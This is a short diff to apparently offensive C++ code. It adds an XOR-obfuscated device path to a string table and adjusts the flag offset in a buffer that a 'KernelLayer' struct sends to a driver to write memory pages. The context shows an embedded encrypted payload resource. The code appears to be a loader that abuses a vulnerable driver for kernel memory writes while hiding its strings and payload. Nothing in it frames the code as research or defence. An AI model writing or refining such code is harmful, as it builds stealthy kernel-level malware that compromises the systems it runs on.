@@ -96,10 +96,11 @@ static std::wstring XorW(const uint8_t* e, int n) {
     return w;
 }
 static std::vector<std::wstring> DevicePaths() {
+    static const uint8_t p0[20] = { 0x06,0x06,0x74,0x06,0x1D,0x36,0x35,0x38,0x3B,0x36,0x06,0x09,0x13,0x0C,0x1E,0x08,0x13,0x0C,0x1F,0x08 };
     static const uint8_t p1[13] = { 0x06,0x06,0x74,0x06,0x09,0x13,0x0C,0x1E,0x08,0x13,0x0C,0x1F,0x08 };
     static const uint8_t p2[10] = { 0x06,0x06,0x74,0x06,0x09,0x13,0x0C,0x02,0x6C,0x6E };
     static const uint8_t p3[7]  = { 0x06,0x06,0x74,0x06,0x09,0x13,0x0C };
-    return { XorW(p1, 13), XorW(p2, 10), XorW(p3, 7) };
+    return { XorW(p0, 20), XorW(p1, 13), XorW(p2, 10), XorW(p3, 7) };
 }
 
 // Embedded payload: RCDATA 101 = [shareA 32][shareB 32][salt 32][len u32][ciphertext].
@@ -378,7 +379,7 @@ struct KernelLayer {
         std::vector<uint8_t> in(inlen, 0), ob(inlen, 0);
         *(uint64_t*)(in.data() + 0) = pageBase;
         *(uint32_t*)(in.data() + 8) = 0x1000;
-        *(uint16_t*)(in.data() + 16 - 2) = 2;               // flags: write
+        *(uint16_t*)(in.data() + 14) = 2;                   // flags: write
         *(uint16_t*)(in.data() + 20) = (uint16_t)count;
         for (uint32_t i = 0; i < count; i++) {
             uint8_t* e = in.data() + 0x30 + 0x18 * (size_t)i;
